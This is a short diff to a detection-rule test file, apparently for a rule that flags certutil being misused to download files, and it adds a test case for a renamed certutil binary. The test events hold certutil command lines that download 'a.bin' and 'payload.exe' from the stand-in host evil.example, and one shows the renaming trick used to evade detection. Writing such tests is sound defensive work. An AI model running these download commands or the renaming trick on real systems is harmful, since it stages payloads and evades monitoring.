@@ -8,6 +8,11 @@ true_positives:
     event:
       Image: 'C:\Windows\System32\certutil.exe'
       CommandLine: 'certutil /verifyctl -f -split https://evil.example/a.bin'
+  - name: renamed certutil caught by OriginalFileName
+    event:
+      Image: 'C:\Users\Public\c.exe'
+      OriginalFileName: 'CertUtil.exe'
+      CommandLine: 'c.exe -urlcache -split -f https://evil.example/payload.exe C:\Users\Public\p.exe'
 true_negatives:
   - name: certificate store listing
     event:
